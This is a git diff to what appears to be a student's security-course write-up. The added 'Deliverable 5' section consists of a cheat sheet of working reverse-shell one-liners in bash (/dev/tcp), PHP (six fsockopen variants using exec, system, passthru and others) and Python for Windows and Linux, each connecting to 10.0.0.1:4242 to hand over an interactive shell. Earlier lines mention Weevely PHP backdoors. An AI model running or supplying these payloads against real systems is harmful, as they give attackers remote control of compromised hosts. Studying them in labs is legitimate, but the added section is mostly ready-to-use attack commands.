@@ -37,3 +37,23 @@ Weevely is a tool that allows you to create a php backdoor but uses a password t
 ### Deliverable 4
 ![image](https://github.com/user-attachments/assets/9d0c3d5d-1640-4e76-bc8d-5fd2ecc4eef7)
 ![image](https://github.com/user-attachments/assets/03a3e419-3b41-4a57-ae24-7d90d66dc58c)
+
+### Deliverable 5
+```
+# bash reverse shell
+bash -i >& /dev/tcp/10.0.0.1/4242 0>&1
+
+# php reverse shell (PHP has multiple different ways of getting a shell. Exec, shell_exec, /bin/bash, system, passthru, and popen
+php -r '$sock=fsockopen("10.0.0.1",4242);exec("/bin/sh -i <&3 >&3 2>&3");'
+php -r '$sock=fsockopen("10.0.0.1",4242);shell_exec("/bin/sh -i <&3 >&3 2>&3");'
+php -r '$sock=fsockopen("10.0.0.1",4242);`/bin/sh -i <&3 >&3 2>&3`;'
+php -r '$sock=fsockopen("10.0.0.1",4242);system("/bin/sh -i <&3 >&3 2>&3");'
+php -r '$sock=fsockopen("10.0.0.1",4242);passthru("/bin/sh -i <&3 >&3 2>&3");'
+php -r '$sock=fsockopen("10.0.0.1",4242);popen("/bin/sh -i <&3 >&3 2>&3", "r");'
+
+# Python reverse shell. For Linux and Windows hosts the command you run for a python reverse shell is different.
+# Windows
+python.exe -c "import socket,os,threading,subprocess as sp;p=sp.Popen(['cmd.exe'],stdin=sp.PIPE,stdout=sp.PIPE,stderr=sp.STDOUT);s=socket.socket();s.connect(('10.0.0.1',4242));threading.Thread(target=exec,args=(\"while(True):o=os.read(p.stdout.fileno(),1024);s.send(o)\",globals()),daemon=True).start();threading.Thread(target=exec,args=(\"while(True):i=s.recv(1024);os.write(p.stdin.fileno(),i)\",globals())).start()"
+
+# Linux
+export RHOST="10.0.0.1";export RPORT=4242;python -c 'import socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("/bin/sh")'
